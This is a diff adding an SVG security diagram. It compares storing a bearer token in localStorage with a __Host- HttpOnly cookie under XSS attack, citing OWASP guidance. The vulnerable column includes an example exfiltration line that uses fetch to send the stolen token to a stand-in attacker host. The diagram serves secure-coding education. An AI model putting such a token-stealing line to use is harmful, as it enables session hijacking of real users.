@@ -1,0 +1,81 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="960" height="480" viewBox="0 0 960 480">
+  <defs>
+    <marker id="arrow-dark" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#1C1C1A"/>
+    </marker>
+    <marker id="arrow-muted" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#6A6963"/>
+    </marker>
+  </defs>
+
+  <rect width="960" height="480" fill="#F0EFEB"/>
+  <path d="M 12,12 L 936,12 L 948,24 L 948,468 L 24,468 L 12,456 Z" fill="none" stroke="#DEDDD6" stroke-width="1"/>
+
+  <!-- Header -->
+  <text x="32" y="42" font-family="DejaVu Sans, sans-serif" font-size="18" font-weight="700" letter-spacing="-0.3" fill="#1C1C1A">BROWSER TOKEN STORAGE UNDER XSS ATTACK</text>
+  <text x="32" y="61" font-family="DejaVu Sans, sans-serif" font-size="11.5" fill="#6A6963">Web Storage (localStorage / sessionStorage) vs. __Host- HttpOnly Cookie Jar · OWASP ASVS 5.0 &amp; HTML5 Security</text>
+  <line x1="32" y1="74" x2="928" y2="74" stroke="#DEDDD6" stroke-width="1"/>
+
+  <!-- Center VS Divider -->
+  <line x1="480" y1="88" x2="480" y2="432" stroke="#DEDDD6" stroke-width="1" stroke-dasharray="4 4"/>
+  <rect x="464" y="246" width="32" height="22" fill="#F0EFEB" stroke="#8F8E88" stroke-width="0.9"/>
+  <text x="480" y="261" text-anchor="middle" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#6A6963">VS</text>
+
+  <!-- LEFT COLUMN: WEB STORAGE (VULNERABLE) -->
+  <rect x="32" y="88" width="136" height="20" fill="none" stroke="#8F8E88" stroke-width="1" stroke-dasharray="3 2"/>
+  <text x="100" y="102" text-anchor="middle" font-family="DejaVu Sans Mono, monospace" font-size="10" font-weight="700" fill="#6A6963">VULNERABLE PATTERN</text>
+  <text x="180" y="102" font-family="DejaVu Sans, sans-serif" font-size="13.5" font-weight="700" fill="#1C1C1A">WEB STORAGE (LOCAL / SESSION)</text>
+
+  <!-- Left Step 1 -->
+  <path d="M 32,122 L 444,122 L 456,134 L 456,198 L 44,198 L 32,186 Z" fill="#F0EFEB" stroke="#8F8E88" stroke-width="1"/>
+  <text x="48" y="143" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#6A6963">01 // TOKEN WRITTEN TO JS STORAGE</text>
+  <text x="48" y="164" font-family="DejaVu Sans Mono, monospace" font-size="11.5" fill="#1C1C1A">window.localStorage.setItem("sid", jwt);</text>
+  <text x="48" y="183" font-family="DejaVu Sans, sans-serif" font-size="11" fill="#6A6963">Accessible to all same-origin scripts and third-party bundles</text>
+
+  <line x1="244" y1="198" x2="244" y2="224" stroke="#6A6963" stroke-width="1.3" marker-end="url(#arrow-muted)"/>
+
+  <!-- Left Step 2 -->
+  <path d="M 32,226 L 444,226 L 456,238 L 456,306 L 44,306 L 32,294 Z" fill="#F0EFEB" stroke="#1C1C1A" stroke-width="1" stroke-dasharray="5 3"/>
+  <text x="48" y="247" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#1C1C1A">02 // XSS PAYLOAD READS TOKEN</text>
+  <text x="48" y="268" font-family="DejaVu Sans Mono, monospace" font-size="11.5" fill="#1C1C1A">const t = localStorage.getItem("sid");</text>
+  <text x="48" y="288" font-family="DejaVu Sans, sans-serif" font-size="11" fill="#4A4944">Any DOM XSS, supply-chain script, or gadget reads raw bearer token</text>
+
+  <line x1="244" y1="306" x2="244" y2="332" stroke="#1C1C1A" stroke-width="1.5" marker-end="url(#arrow-dark)"/>
+
+  <!-- Left Step 3 (Breach) -->
+  <path d="M 32,334 L 444,334 L 456,346 L 456,424 L 44,424 L 32,412 Z" fill="#1C1C1A"/>
+  <text x="48" y="356" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#B3B0A4">03 // EXFILTRATED &amp; REPLAYED [COMPROMISE]</text>
+  <text x="48" y="378" font-family="DejaVu Sans Mono, monospace" font-size="11" fill="#F0EFEB">fetch("https://attacker.tld/steal?t=" + t);</text>
+  <text x="48" y="402" font-family="DejaVu Sans, sans-serif" font-size="11" fill="#DCDAD2">Attacker replays stolen token from any external device or IP</text>
+
+  <!-- RIGHT COLUMN: __Host- HttpOnly COOKIE JAR (RECOMMENDED) -->
+  <rect x="504" y="88" width="142" height="20" fill="#1C1C1A"/>
+  <text x="575" y="102" text-anchor="middle" font-family="DejaVu Sans Mono, monospace" font-size="10" font-weight="700" fill="#F0EFEB">RECOMMENDED PATTERN</text>
+  <text x="658" y="102" font-family="DejaVu Sans, sans-serif" font-size="13.5" font-weight="700" fill="#1C1C1A">__HOST- HTTPONLY COOKIE JAR</text>
+
+  <!-- Right Step 1 -->
+  <path d="M 504,122 L 916,122 L 928,134 L 928,198 L 516,198 L 504,186 Z" fill="#F0EFEB" stroke="#1C1C1A" stroke-width="1.2"/>
+  <text x="520" y="143" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#1C1C1A">01 // SERVER SETS HARDENED COOKIE</text>
+  <text x="520" y="164" font-family="DejaVu Sans Mono, monospace" font-size="10.8" fill="#1C1C1A">Set-Cookie: __Host-sid=9f8a..; Secure; HttpOnly;</text>
+  <text x="520" y="183" font-family="DejaVu Sans Mono, monospace" font-size="10.8" fill="#4A4944">            SameSite=Lax; Path=/</text>
+
+  <line x1="716" y1="198" x2="716" y2="224" stroke="#1C1C1A" stroke-width="1.5" marker-end="url(#arrow-dark)"/>
+
+  <!-- Right Step 2 -->
+  <path d="M 504,226 L 916,226 L 928,238 L 928,306 L 516,306 L 504,294 Z" fill="#F0EFEB" stroke="#1C1C1A" stroke-width="1.2"/>
+  <text x="520" y="247" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#1C1C1A">02 // BROWSER COOKIE JAR ISOLATION</text>
+  <text x="520" y="268" font-family="DejaVu Sans, sans-serif" font-size="11.5" fill="#1C1C1A">HttpOnly hides __Host-sid from document.cookie &amp; all JS APIs</text>
+  <text x="520" y="288" font-family="DejaVu Sans, sans-serif" font-size="10.2" fill="#4A4944">__Host- locks cookie to exact HTTPS origin (blocks subdomain forgery)</text>
+
+  <line x1="716" y1="306" x2="716" y2="332" stroke="#1C1C1A" stroke-width="1.5" marker-end="url(#arrow-dark)"/>
+
+  <!-- Right Step 3 (Protected) -->
+  <path d="M 504,334 L 916,334 L 928,346 L 928,424 L 516,424 L 504,412 Z" fill="#F0EFEB" stroke="#1C1C1A" stroke-width="2"/>
+  <path d="M 509,339 L 914,339 L 923,348 L 923,419 L 518,419 L 509,410 Z" fill="none" stroke="#DEDDD6" stroke-width="0.9"/>
+  <text x="524" y="358" font-family="DejaVu Sans Mono, monospace" font-size="10.5" font-weight="700" fill="#1C1C1A">03 // XSS EXFILTRATION BLOCKED [ISOLATED]</text>
+  <text x="524" y="380" font-family="DejaVu Sans Mono, monospace" font-size="11" fill="#1C1C1A">document.cookie === ""  // Opaque ID stays in browser jar</text>
+  <text x="524" y="402" font-family="DejaVu Sans, sans-serif" font-size="11" fill="#4A4944">Browser auto-attaches cookie only to first-party HTTPS requests</text>
+
+  <!-- Footer -->
+  <text x="32" y="454" font-family="DejaVu Sans Mono, monospace" font-size="9.5" letter-spacing="1.2" fill="#8F8E88">FIG 02 · BROWSER ISOLATION MODEL · OWASP HTML5 SECURITY CHEAT SHEET · ASVS V3 &amp; V7</text>
+</svg>
